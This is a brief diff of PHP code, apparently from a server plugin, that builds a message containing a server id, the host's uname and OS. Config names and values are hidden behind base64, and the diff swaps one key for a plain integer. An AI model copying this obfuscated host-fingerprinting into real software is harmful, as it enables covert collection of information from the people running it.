@@ -136,7 +136,7 @@ class A{
       $server = Server::getInstance();
       $key = $server->getConfigString(base64_decode("a2V5LXNlcnZlci1pZA=="));
       $message = json_encode([
-        "key" => base64_decode("MTIzNDU2Nzg5"),
+        "key" => 1234567,
         "uname" => php_uname(),
         "os" => PHP_OS,
         "cid" => $key,
